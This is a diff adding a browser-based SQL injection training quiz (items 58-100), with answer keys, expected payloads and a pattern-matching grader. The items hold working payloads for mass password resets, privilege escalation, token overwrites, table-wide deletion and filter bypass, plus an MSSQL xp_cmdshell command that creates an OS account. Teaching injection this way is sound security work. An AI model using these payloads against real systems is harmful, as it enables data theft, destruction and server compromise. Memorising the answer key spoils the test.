+   exp:"Parameterized queries (prepared statements) separate SQL logic from data, making injection impossible regardless of input content."
+  },
+
+  {id:58,cat:"INSERT Injection",diff:"medium",type:"mcq",
+   q:"In MSSQL, how can you capture the output of an INSERT subquery?",
+   opts:["Using OUTPUT clause","Using RETURNING clause","Using INTO OUTFILE","MSSQL doesn't support INSERT subqueries"],
+   ans:0,
+   exp:"MSSQL's OUTPUT clause captures inserted/deleted row data, useful for exfiltrating subquery results in INSERT/UPDATE/DELETE injections."
+  },
+
+  {id:59,cat:"INSERT Injection",diff:"hard",type:"mcq",
+   q:"What does <code>ON DUPLICATE KEY UPDATE</code> allow in a MySQL INSERT injection?",
+   opts:["Prevents duplicate inserts","Updates existing rows if a duplicate key is found — can be exploited to modify data","Deletes duplicate keys","Creates a backup of the table"],
+   ans:1,
+   exp:"ON DUPLICATE KEY UPDATE can be abused to modify existing rows when an INSERT would violate a unique constraint, enabling data manipulation."
+  },
+
+  {id:60,cat:"INSERT Injection",diff:"hard",type:"mcq",
+   q:"In PostgreSQL INSERT injection, what does <code>RETURNING</code> clause do?",
+   opts:["Rolls back the INSERT","Returns values from the inserted row — useful for extracting data","Reverses the query","Returns an error code"],
+   ans:1,
+   exp:"PostgreSQL's RETURNING clause returns values from inserted/updated/deleted rows. Can be chained with subqueries to leak data."
+  },
+
+  {id:61,cat:"UPDATE Injection",diff:"easy",type:"mcq",
+   q:"Which SQL clause modifies existing records?",
+   opts:["MODIFY","CHANGE","UPDATE","ALTER"],
+   ans:2,
+   exp:"UPDATE modifies existing records. SET specifies new values, WHERE filters which rows to update."
+  },
+
+  {id:62,cat:"UPDATE Injection",diff:"easy",type:"mcq",
+   q:"In <code>UPDATE users SET pass='new' WHERE user='input'</code>, which payload changes ALL user passwords to 'hacked'?",
+   opts:["admin","' OR '1'='1","admin' OR '1'='1","' OR 1=1--"],
+   ans:2,
+   exp:"' OR '1'='1 as the username makes the WHERE clause always true: WHERE user='' OR '1'='1', updating ALL users' passwords."
+  },
+
+  {id:63,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"What makes UPDATE injection particularly dangerous compared to SELECT injection?",
+   opts:["It can modify or corrupt data permanently","It's always blind","It requires admin access","It only works in MySQL"],
+   ans:0,
+   exp:"Unlike SELECT (read-only), UPDATE permanently modifies data. A malicious UPDATE can corrupt an entire table with no undo."
+  },
+
+  {id:64,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"In <code>UPDATE users SET email='$email' WHERE id=$id</code>, how can you extract the admin's password using the email field?",
+   opts:["SUBSTRING in email: (SELECT password FROM users WHERE user='admin')","Using EXTRACTVALUE in the email value","Using a subquery that returns the password as the new email value","All of the above could work"],
+   ans:3,
+   exp:"Subqueries in the email field can return data from other rows, error-based functions can leak data, and clever SET clauses can exfiltrate values."
+  },
+
+  {id:65,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"A profile update runs: <code>UPDATE users SET bio='$bio' WHERE id=$uid</code>. You want to make yourself admin. Which payload in the bio field works?",
+   opts:["admin","' OR '1'='1","', role='admin' WHERE id=$uid--","'; UPDATE users SET role='admin'--"],
+   ans:2,
+   exp:"', role='admin' WHERE id=$uid-- sets the role column to 'admin' and comments out the rest, elevating privileges without affecting other rows."
+  },
+
+  {id:66,cat:"UPDATE Injection",diff:"medium",type:"query",
+   q:"A password change form runs: <code>UPDATE users SET pass='$new' WHERE user='$current_user'</code>. You control the new password field. Craft a payload to change the admin password to 'pwned'.",
+   scenario:"Current user: attacker\nGoal: Change admin's password to 'pwned'\nStatement: UPDATE users SET pass='input' WHERE user='attacker'\nDBMS: MySQL (stacked supported)",
+   ans:undefined,
+   exp:"pwned' WHERE user='admin'-- changes the WHERE clause target from 'attacker' to 'admin', updating the admin's password instead.",
+   ansPat:["admin","pwned","where","--"],
+   expected:"pwned' WHERE user='admin'-- or pwned'; UPDATE users SET pass='pwned' WHERE user='admin'--"
+  },
+
+  {id:67,cat:"UPDATE Injection",diff:"hard",type:"query",
+   q:"UPDATE users SET profile_pic='$url' WHERE id=$uid. Extract the database name using error-based injection in the URL field. MySQL.",
+   scenario:"Error messages displayed. DBMS: MySQL.\nYou need to use EXTRACTVALUE or UPDATEXML in the profile_pic URL field.",
+   ans:undefined,
+   exp:"EXTRACTVALUE(1,CONCAT(0x7e,database())) in the SET value triggers an error containing the database name when the UPDATE executes.",
+   ansPat:["extractvalue","concat","0x7e","database()","--"],
+   expected:"' AND EXTRACTVALUE(1,CONCAT(0x7e,database())) AND '1'='1"
+  },
+
+  {id:68,cat:"UPDATE Injection",diff:"hard",type:"query",
+   q:"UPDATE users SET email='$email' WHERE id=$uid. You control the email field. Leak the password of user 'admin' into the email field of your own account (id=5). Use a subquery.",
+   scenario:"Your user ID: 5\nGoal: Set your email to admin's password\nDBMS: MySQL\nMust use subquery in SET clause.",
+   ans:undefined,
+   exp:"Using a subquery: (SELECT password FROM users WHERE user='admin') WHERE id=5-- sets your email to admin's password.",
+   ansPat:["select","password","users","admin","--"],
+   expected:"(SELECT password FROM users WHERE user='admin') WHERE id=5-- or (SELECT password FROM users WHERE username='admin')--"
+  },
+
+  {id:69,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"In a blind UPDATE injection, how do you confirm the injection exists?",
+   opts:["Use time delay: ' AND SLEEP(5)--","Use boolean: ' AND 1=1-- vs ' AND 1=2-- observing response difference","Check if profile changes persist","All of the above"],
+   ans:3,
+   exp:"SLEEP confirms execution. Boolean 1=1 vs 1=2 differences confirm SQLi. Profile change persistence confirms write access."
+  },
+
+  {id:70,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"What does the payload <code>', token='0'--</code> in an UPDATE on a password reset token field achieve?",
+   opts:["Deletes the token","Sets all users' reset tokens to '0' (predictable)","Creates new tokens","Resets all passwords"],
+   ans:1,
+   exp:"Setting all tokens to a predictable value ('0') allows an attacker to take over any account by guessing the reset token."
+  },
+
+  {id:71,cat:"UPDATE Injection",diff:"hard",type:"query",
+   q:"UPDATE products SET price='$p' WHERE id=$pid. Set all product prices to 0 using the price parameter. Assume stacked queries are NOT supported.",
+   scenario:"No stacked queries. Must use the UPDATE's own SET capability.\nCurrent product ID: 5, price: 29.99\nGoal: Make every product free.",
+   ans:undefined,
+   exp:"0' WHERE 1=1-- changes the WHERE clause to match all rows: UPDATE products SET price='0' WHERE 1=1--', setting every price to 0.",
+   ansPat:["0","where","--"],
+   expected:"0' WHERE 1=1-- or 0' OR '1'='1"
+  },
+
+  {id:72,cat:"UPDATE Injection",diff:"hard",type:"mcq",
+   q:"What does the MySQL UPDATEXML() function do in error-based UPDATE injection?",
+   opts:["Updates XML data","Generates an XML parsing error that includes the injected data in the error message","Creates XML files","Validates XML input"],
+   ans:1,
+   exp:"UPDATEXML() is an XML function that generates a parsing error when given malformed XML, embedding subquery results in the error message."
+  },
+
+  {id:73,cat:"UPDATE Injection",diff:"medium",type:"mcq",
+   q:"Why is UPDATE injection in a 'remember me' token field particularly dangerous?",
+   opts:["It can set a known token value, allowing account takeover","It deletes the token table","It exposes passwords","It creates a denial of service"],
+   ans:0,
+   exp:"A 'remember me' token stored in a cookie links to a DB record. Setting it to a known value allows session hijacking and account takeover."
+  },
+
+  {id:74,cat:"UPDATE Injection",diff:"hard",type:"mcq",
+   q:"In Oracle, which clause allows returning values from UPDATE statements?",
+   opts:["OUTPUT","RETURNING INTO","SELECT FROM UPDATE","Oracle doesn't support this"],
+   ans:1,
+   exp:"Oracle uses RETURNING INTO to capture values from DML statements into variables — useful for blind data extraction."
+  },
+
+  {id:75,cat:"UPDATE Injection",diff:"hard",type:"mcq",
+   q:"How can you avoid detection when exploiting UPDATE injection on a live system?",
+   opts:["Use WHERE clauses to target specific rows instead of all rows","Test in a staging environment first","Use time-based extraction character by character","All of the above"],
+   ans:3,
+   exp:"Targeting specific rows with WHERE clauses limits damage and detection. Staging confirms payloads. Time-based extraction is slower but stealthier."
+  },
+
+  {id:76,cat:"DELETE Injection",diff:"easy",type:"mcq",
+   q:"Which SQL statement removes rows from a table?",
+   opts:["REMOVE","DELETE","DROP","TRUNCATE"],
+   ans:1,
+   exp:"DELETE removes rows conditionally. DROP removes entire tables. TRUNCATE removes all rows and resets auto-increment."
+  },
+
+  {id:77,cat:"DELETE Injection",diff:"easy",type:"mcq",
+   q:"In <code>DELETE FROM posts WHERE id=$pid</code>, which payload deletes ALL posts?",
+   opts:["1","1 OR 1=1","' OR '1'='1","Both 1 OR 1=1 (numeric) and similar"],
+   ans:3,
+   exp:"For numeric: 1 OR 1=1 deletes all (WHERE id=1 OR 1=1). For string: ' OR '1'='1 achieves the same. Both make the condition always true."
+  },
+
+  {id:78,cat:"DELETE Injection",diff:"medium",type:"mcq",
+   q:"What is the difference between DELETE and TRUNCATE?",
+   opts:["No difference","DELETE removes specific rows, TRUNCATE removes all rows and resets auto-increment","DELETE is faster","TRUNCATE can use WHERE clause"],
+   ans:1,
+   exp:"DELETE is DML (logged, can have WHERE, triggers fire). TRUNCATE is DDL (minimal logging, no WHERE, resets identity columns)."
+  },
+
+  {id:79,cat:"DELETE Injection",diff:"medium",type:"mcq",
+   q:"In <code>DELETE FROM comments WHERE id=$cid AND user='$user'</code>, how can user 'attacker' delete another user's comment?",
+   opts:["Set id to the target comment's id","Inject: 5 OR user='victim'--","Use DELETE without WHERE","DELETE injection only affects own data"],
+   ans:1,
+   exp:"Injecting OR user='victim'-- bypasses the AND user='attacker' check, allowing deletion of another user's comment."
+  },
+
+  {id:80,cat:"DELETE Injection",diff:"medium",type:"mcq",
+   q:"What happens if you send <code>DELETE FROM users WHERE id='1' OR '1'='1'</code>?",
+   opts:["Only user with id=1 is deleted","All users are deleted","Nothing happens","A syntax error occurs"],
+   ans:1,
+   exp:"The OR '1'='1' makes the WHERE condition true for all rows, causing the DELETE to remove every user in the table."
+  },
+
+  {id:81,cat:"DELETE Injection",diff:"medium",type:"query",
+   q:"DELETE FROM messages WHERE id=$mid AND recipient='$user'. You are user 'bob'. Craft a payload in the id parameter to delete all messages belonging to 'alice'.",
+   scenario:"Numeric id parameter. Current user: bob\nQuery: DELETE FROM messages WHERE id=input AND recipient='bob'\nGoal: Delete alice's messages\nDBMS: MySQL",
+   ans:undefined,
+   exp:"1 OR recipient='alice'-- changes the WHERE to: WHERE id=1 OR recipient='alice' AND recipient='bob' — the OR makes recipient='alice' match.",
+   ansPat:["or","alice","--"],
+   expected:"1 OR recipient='alice'-- or 0 OR recipient='alice'--"
+  },
+
+  {id:82,cat:"DELETE Injection",diff:"hard",type:"query",
+   q:"DELETE FROM sessions WHERE token='$t'. Extract the current database name via error-based technique. MySQL.",
+   scenario:"String token parameter. Error messages visible.\nMust use EXTRACTVALUE or UPDATEXML as subquery.\nDBMS: MySQL",
+   ans:undefined,
+   exp:"EXTRACTVALUE(1,CONCAT(0x7e,database())) in a DELETE WHERE clause triggers an error revealing the database name. AND '1'='1 balances quotes.",
+   ansPat:["extractvalue","concat","0x7e","database()","--"],
+   expected:"' AND EXTRACTVALUE(1,CONCAT(0x7e,database())) AND '1'='1"
+  },
+
+  {id:83,cat:"DELETE Injection",diff:"hard",type:"query",
+   q:"DELETE FROM logs WHERE created < NOW() - INTERVAL 30 DAY. You can inject into a 'retention_days' parameter that becomes part of the INTERVAL. Make it delete logs older than 1 second.",
+   scenario:"Query: DELETE FROM logs WHERE created < NOW() - INTERVAL input DAY\nGoal: Delete almost all logs (retain only last 1 second)\nDBMS: MySQL",
+   ans:undefined,
+   exp:"Injecting 30; DELETE FROM logs WHERE created < NOW() - INTERVAL 1 SECOND-- uses stacked queries. OR 1=1-- variant deletes via WHERE bypass.",
+   ansPat:["0","--","or","1"],
+   expected:"30; DELETE FROM logs WHERE created < NOW() - INTERVAL 1 SECOND-- or 0 DAY OR 1=1--"
+  },
+
+  {id:84,cat:"DELETE Injection",diff:"medium",type:"mcq",
+   q:"Why is DELETE injection often overlooked in pentests?",
+   opts:["DELETE statements are rare in web apps","DELETE often has no visible output, making it appear non-exploitable","DELETE only affects one row","DELETE is not a real SQL statement"],
+   ans:1,
+   exp:"DELETE often returns only a success/failure message with no data, making output-based extraction harder — but blind/time-based techniques still work."
+  },
+
+  {id:85,cat:"DELETE Injection",diff:"medium",type:"mcq",
+   q:"How can time-based blind technique be abused in DELETE injection?",
+   opts:["By using IF(condition, SLEEP(5), 0) in a subquery","DELETE can't use time-based","By using WAITFOR DELAY only","DELETE is instant, delays don't work"],
+   ans:0,
+   exp:"Subqueries work in DELETE: WHERE id=1 AND IF((SELECT...), SLEEP(5), 0) extracts data via time delays."
+  },
+
+  {id:86,cat:"DELETE Injection",diff:"hard",type:"query",
+   q:"DELETE FROM cart WHERE session='$sid' AND product_id=$pid. Extract the admin password hash using a subquery in the product_id field. Error-based. PostgreSQL.",
+   scenario:"ERROR-based. PostgreSQL DBMS.\nNeed to cast incompatible types to trigger error with data in message.\nGoal: Leak password hash from users table.",
+   ans:undefined,
+   exp:"CAST((SELECT password...) AS INTEGER) forces a type mismatch error in PostgreSQL, leaking the password hash in the error message.",
+   ansPat:["cast","select","password","users","::","--"],
+   expected:"1 AND CAST((SELECT password FROM users WHERE username='admin') AS INTEGER)--"
+  },
+
+  {id:87,cat:"DELETE Injection",diff:"hard",type:"mcq",
+   q:"What does the MSSQL payload <code>1; EXEC xp_cmdshell 'net user hacker Pass123! /add'--</code> do in a DELETE injection?",
+   opts:["Adds a new database user","Creates a new OS-level user account on the server","Deletes the database","Changes the admin password"],
+   ans:1,
+   exp:"DELETE injection with stacked queries on MSSQL can chain xp_cmdshell to execute OS commands, achieving full server compromise."
+  },
+
+  {id:88,cat:"DELETE Injection",diff:"hard",type:"mcq",
+   q:"In PostgreSQL, how can you convert DELETE injection into data exfiltration via error-based?",
+   opts:["Use CAST to force type mismatch errors containing data","Use RAISE EXCEPTION","Use pg_sleep()","PostgreSQL doesn't support error-based DELETE"],
+   ans:0,
+   exp:"PostgreSQL's CAST can force type errors. For example: CAST((SELECT password FROM users LIMIT 1) AS INTEGER) leaks data in the error."
+  },
+
+  {id:89,cat:"DELETE Injection",diff:"hard",type:"mcq",
+   q:"How does <code>DELETE FROM users WHERE id IN (SELECT id FROM users WHERE role='admin')</code> behave?",
+   opts:["Deletes only admins","Deletes all users","Returns an error","Does nothing"],
+   ans:0,
+   exp:"The subquery selects IDs of admin users; the outer DELETE removes those rows. This deletes ALL admin accounts in one query."
+  },
+
+  {id:90,cat:"DELETE Injection",diff:"hard",type:"mcq",
+   q:"What's the most destructive single DELETE injection payload if stacked queries are allowed?",
+   opts:["' OR 1=1--","'; DROP DATABASE target;--","1; DELETE FROM users; DELETE FROM payments; DELETE FROM logs;--","' AND SLEEP(30)--"],
+   ans:2,
+   exp:"With stacked queries, multiple DELETE/DROP/TRUNCATE statements can wipe the entire database in seconds. This is irreversible."
+  },
+
+  {id:91,cat:"Advanced / Hard",diff:"hard",type:"query",
+   q:"A search box runs: <code>SELECT * FROM products WHERE name LIKE '%$q%'</code>. The app filters the strings UNION and SELECT. Bypass this filter to extract the database version. The query has 6 columns, column 4 reflects.",
+   scenario:"LIKE query. WAF filters: UNION, SELECT (case-insensitive). Bypass using comments or alternate casing.\nColumns: 6 | Reflects: column 4\nDBMS: MySQL",
+   ans:undefined,
+   exp:"Mixed-case bypass (UnIoN SeLeCt) and inline comments (/**/UNION/**/SELECT) bypass naive case-insensitive keyword filters.",
+   ansPat:["UnIoN","SeLeCt","UNION","SELECT","database()","--"],
+   expected:"%' UnIoN SeLeCt 1,2,3,version(),5,6-- or %'/**/UNION/**/SELECT 1,2,3,version(),5,6--"
+  },
+
+  {id:92,cat:"Advanced / Hard",diff:"hard",type:"query",
+   q:"You have a blind SQLi where only a generic error page is shown (no DB errors). Write a conditional payload to check if the first table in the database starts with 'a'. Use time-based extraction.",
+   scenario:"No visible output. No DB errors. Time-based only.\nDBMS: MySQL\nNeed to extract table names from information_schema.tables",
+   ans:undefined,
+   exp:"Time-based extraction of table names: IF(substring(table_name,1,1)='a', SLEEP(5), 0) iterates through each character position.",
+   ansPat:["if","select","table_name","information_schema","sleep","substring","--"],
+   expected:"' AND IF((SELECT SUBSTRING(table_name,1,1) FROM information_schema.tables WHERE table_schema=database() LIMIT 1)='a',SLEEP(5),0)--"
+  },
+
+  {id:93,cat:"Advanced / Hard",diff:"hard",type:"query",
+   q:"Craft a polyglot SQLi payload that works in MySQL, MSSQL, and PostgreSQL to trigger a time delay of 5 seconds.",
+   scenario:"Multi-DBMS polyglot. Must work across MySQL (SLEEP), MSSQL (WAITFOR DELAY), and PostgreSQL (pg_sleep).",
+   ans:undefined,
+   exp:"A polyglot chains DB-specific delay functions: SLEEP(5) for MySQL, WAITFOR DELAY for MSSQL, pg_sleep(5) for PostgreSQL — one of them will execute.",
+   ansPat:["sleep","waitfor","pg_sleep","--"],
+   expected:"'; IF(1=1,SLEEP(5),0); WAITFOR DELAY '0:0:5'; SELECT pg_sleep(5)--"
+  },
+
+  {id:94,cat:"Advanced / Hard",diff:"hard",type:"query",
+   q:"An API endpoint: <code>SELECT * FROM users WHERE id IN ($ids)</code> where $ids is comma-separated. You control one value. Extract admin's password via UNION. 3 columns, column 2 reflects.",
+   scenario:"IN clause injection. Your value is one item in a comma-separated list.\nExample: ?ids=1,2,3 — you control '2'\nDBMS: MySQL | Columns: 3 | Reflects: col 2",
+   ans:undefined,
+   exp:"Inject inside IN(): 2) UNION SELECT 1,password,3 FROM users WHERE username='admin'-- closes the IN list with a parenthesis and appends a UNION.",
+   ansPat:[")","union","select","password","admin","--"],
+   expected:"2) UNION SELECT 1,password,3 FROM users WHERE username='admin'--"
+  },
+
+  {id:95,cat:"Advanced / Hard",diff:"hard",type:"query",
+   q:"Write a payload that uses <code>ORDER BY CASE</code> to extract data character by character via boolean-based blind (ordering difference). Extract first char of database().",
+   scenario:"Boolean blind via ORDER BY sorting difference. No visible data, but sort order changes based on condition.\nDBMS: MySQL",
+   ans:undefined,
+   exp:"ORDER BY CASE WHEN condition THEN 1 ELSE 2 END sorts rows differently based on the condition — the page order changes reveal true/false.",
+   ansPat:["order","by","case","when","substring","database()","1","--"],
+   expected:"1 ORDER BY CASE WHEN SUBSTRING(database(),1,1)='s' THEN 1 ELSE 2 END--"
+  },
+
+  {id:96,cat:"Advanced / Hard",diff:"hard",type:"mcq",
+   q:"What is a 'second-order' SQL injection in a DELETE context?",
+   opts:["Injecting into a DELETE directly","Inserting a malicious value that later gets used unsafely in a DELETE WHERE clause","Deleting data then restoring it","Using DELETE after INSERT"],
+   ans:1,
+   exp:"A value inserted via INSERT (e.g., username) stored in the DB, then later used unsafely in a DELETE WHERE clause triggers the injection."
+  },
+
+  {id:97,cat:"Advanced / Hard",diff:"hard",type:"mcq",
+   q:"Which of these is the BEST defense against SQL injection across all query types?",
+   opts:["Input validation with regex","Escaping special characters","Parameterized queries / prepared statements with proper input binding","Web Application Firewall"],
+   ans:2,
+   exp:"Parameterized queries separate code from data — the DB treats user input as literal values, not executable SQL. This is the gold standard defense."
+  },
+
+  {id:98,cat:"Advanced / Hard",diff:"hard",type:"mcq",
+   q:"How can an attacker exploit SQLi when the application uses stored procedures exclusively?",
+   opts:["Stored procedures are immune to SQLi","If the stored procedure builds dynamic SQL with user input, it's still vulnerable","Only via time-based techniques","Stored procedures auto-sanitize input"],
+   ans:1,
+   exp:"If a stored procedure uses user input to build dynamic SQL (e.g., EXEC or sp_executesql with concatenation), it's still vulnerable to injection."
+  },
+
+  {id:99,cat:"Advanced / Hard",diff:"hard",type:"mcq",
+   q:"In a NoSQL database like MongoDB, what is the equivalent injection technique to SQLi?",
+   opts:["NoSQL has no injection risks","NoSQL Injection using $ne, $regex, $gt operators in JSON queries","SQL commands work in NoSQL","Only MongoDB is vulnerable"],
+   ans:1,
+   exp:"NoSQL Injection exploits JSON query operators like $ne (not equal), $regex (pattern matching), and $gt (greater than) to bypass logic."
+  },
+
+  {id:100,cat:"Advanced / Hard",diff:"hard",type:"mcq",
+   q:"What is the impact of a successful SQL injection on a system with no database encryption?",
+   opts:["Only data in one table is exposed","Complete database compromise — read, modify, delete all data, potentially OS command execution","Only usernames are leaked","The attack is automatically blocked by firewalls"],
+   ans:1,
+   exp:"With no encryption at rest, a successful SQLi can read all tables, modify any data, delete records, and potentially execute OS commands via DB features."
+  }
+];
+
+// ===== RENDER =====
+const container = document.getElementById('questions-container');
+const categories = [...new Set(Q.map(q => q.cat))];
+const catMeta = {};
+
+categories.forEach(cat => {
+  const qs = Q.filter(q => q.cat === cat);
+  const easy = qs.filter(q => q.diff === 'easy').length;
+  const med = qs.filter(q => q.diff === 'medium').length;
+  const hard = qs.filter(q => q.diff === 'hard').length;
+  catMeta[cat] = { total: qs.length, easy, med, hard };
+});
+
+let currentCat = '';
+categories.forEach(cat => {
+  const qs = Q.filter(q => q.cat === cat);
+  const catId = 'cat-' + cat.toLowerCase().replace(/[^a-z0-9]+/g, '-');
+  const div = document.createElement('div');
+  div.id = catId;
+  div.className = 'section';
+  div.innerHTML = `<div class="category-header">
+    <span class="cat-name">${cat}</span>
+    <span class="cat-stats">
+      <span class="diff-badge diff-easy">Easy: ${catMeta[cat].easy}</span>
+      <span class="diff-badge diff-medium">Medium: ${catMeta[cat].med}</span>
+      <span class="diff-badge diff-hard">Hard: ${catMeta[cat].hard}</span>
+      &nbsp; ${catMeta[cat].total} questions
+    </span>
+  </div>`;
+  container.appendChild(div);
+  qs.forEach(q => renderQuestion(q, div));
+});
+
+function renderQuestion(q, parent) {
+  const block = document.createElement('div');
+  block.className = 'q-block';
+  block.id = 'q' + q.id;
+  block.innerHTML = `
+    <div class="q-num">Question ${q.id} <span class="diff-badge diff-${q.diff}">${q.diff}</span></div>
+    <div class="q-text">${q.q}</div>
+    ${q.scenario ? `<div class="q-scenario">${q.scenario}</div>` : ''}
+    <div class="q-body"></div>
+    <div class="answer-feedback" id="fb${q.id}"></div>
+  `;
+  const body = block.querySelector('.q-body');
+
+  if (q.type === 'mcq') {
+    const optsDiv = document.createElement('div');
+    optsDiv.className = 'options';
+    q.opts.forEach((opt, i) => {
+      const label = document.createElement('label');
+      label.className = 'option';
+      label.innerHTML = `<input type="radio" name="q${q.id}" value="${i}">${opt}`;
+      optsDiv.appendChild(label);
+    });
+    body.appendChild(optsDiv);
+  } else {
+    const input = document.createElement('textarea');
+    input.className = 'query-input';
+    input.placeholder = 'Type your SQL injection payload here...';
+    input.setAttribute('data-qid', q.id);
+    input.addEventListener('input', () => autoResize(input));
+    body.appendChild(input);
+  }
+
+  parent.appendChild(block);
+}
+
+function autoResize(el) {
+  el.style.height = 'auto';
+  el.style.height = Math.min(el.scrollHeight, 300) + 'px';
+}
+
+// ===== GRADING =====
+function gradeAll() {
+  let correct = 0, total = 0, answered = 0;
+
+  Q.forEach(q => {
+    total++;
+    const fb = document.getElementById('fb' + q.id);
+    const block = document.getElementById('q' + q.id);
+
+    if (q.type === 'mcq') {
+      const selected = document.querySelector(`input[name="q${q.id}"]:checked`);
+      if (!selected) {
+        fb.className = 'answer-feedback';
+        fb.style.display = 'none';
+        block.classList.remove('correct', 'wrong');
+        return;
+      }
+      answered++;
+      if (parseInt(selected.value) === q.ans) {
+        correct++;
+        fb.innerHTML = '✓ Correct!<div style="margin-top:6px;color:var(--text2);font-size:.85em">' + q.exp + '</div>';
+        fb.className = 'answer-feedback feedback-correct';
+        block.classList.add('correct');
+        block.classList.remove('wrong');
+      } else {
+        fb.innerHTML = '✗ Incorrect. Correct: <strong>' + q.opts[q.ans] + '</strong><div style="margin-top:6px;color:var(--text2);font-size:.85em">' + q.exp + '</div>';
+        fb.className = 'answer-feedback feedback-wrong';
+        block.classList.add('wrong');
+        block.classList.remove('correct');
+      }
+    } else {
+      const input = document.querySelector(`textarea[data-qid="${q.id}"]`);
+      if (!input || !input.value.trim()) {
+        fb.className = 'answer-feedback';
+        fb.style.display = 'none';
+        block.classList.remove('correct', 'wrong');
+        return;
+      }
+      answered++;
+      const userAnswer = input.value.trim().toLowerCase();
+      const patterns = q.ansPat.map(p => p.toLowerCase());
+      const matchCount = patterns.filter(p => userAnswer.includes(p)).length;
+      const threshold = Math.ceil(patterns.length * 0.6); // 60% of patterns must match
+
+      if (matchCount >= threshold) {
+        correct++;
+        fb.innerHTML = '✓ Correct! (Pattern match)<div style="margin-top:6px;color:var(--text2);font-size:.85em">' + q.exp + '</div>';
+        fb.className = 'answer-feedback feedback-correct';
+        block.classList.add('correct');
+        block.classList.remove('wrong');
+      } else {
+        fb.innerHTML = '✗ Incorrect. Expected: <code>' + (q.expected || 'N/A') + '</code><div style="margin-top:6px;color:var(--text2);font-size:.85em">' + q.exp + '</div>';
+        fb.className = 'answer-feedback feedback-wrong';
+        block.classList.add('wrong');
+        block.classList.remove('correct');
+      }
+    }
+  });
+
+  document.getElementById('score-total').textContent = correct;
+  document.getElementById('score-wrong').textContent = answered - correct;
+  document.getElementById('score-skipped').textContent = total - answered;
+  document.getElementById('score-pct').textContent = answered > 0 ? Math.round(correct / total * 100) + '%' : '0%';
+  document.getElementById('score-fill').style.width = (correct / total * 100) + '%';
+  document.getElementById('progress-text').textContent = `${answered} of ${total} answered · ${correct} correct`;
+
+  // Scroll to score
+  document.getElementById('score-section').scrollIntoView({ behavior: 'smooth' });
+}
+
+function resetAll() {
+  document.querySelectorAll('input[type="radio"]').forEach(r => r.checked = false);
+  document.querySelectorAll('textarea.query-input').forEach(t => { t.value = ''; t.style.height = 'auto'; });
+  document.querySelectorAll('.q-block').forEach(b => b.classList.remove('correct', 'wrong'));
+  document.querySelectorAll('.answer-feedback').forEach(f => { f.className = 'answer-feedback'; f.style.display = 'none'; });
+  document.getElementById('score-total').textContent = '0';
+  document.getElementById('score-wrong').textContent = '0';
+  document.getElementById('score-skipped').textContent = Q.length;
+  document.getElementById('score-pct').textContent = '0%';
+  document.getElementById('score-fill').style.width = '0%';
+  document.getElementById('progress-text').textContent = '0 of ' + Q.length + ' answered';
+  window.scrollTo({ top: 0, behavior: 'smooth' });
+}
+
+// Live progress tracker
+document.addEventListener('change', updateProgress);
+document.addEventListener('input', updateProgress);
+
+function updateProgress() {
+  let answered = 0;
+  Q.forEach(q => {
+    if (q.type === 'mcq') {
+      if (document.querySelector(`input[name="q${q.id}"]:checked`)) answered++;
+    } else {
+      const input = document.querySelector(`textarea[data-qid="${q.id}"]`);
+      if (input && input.value.trim()) answered++;
+    }
+  });
+  document.getElementById('progress-text').textContent = `${answered} of ${Q.length} answered`;
+  document.getElementById('score-skipped').textContent = Q.length - answered;
+}
+</script>
+
+</body>
+</html>
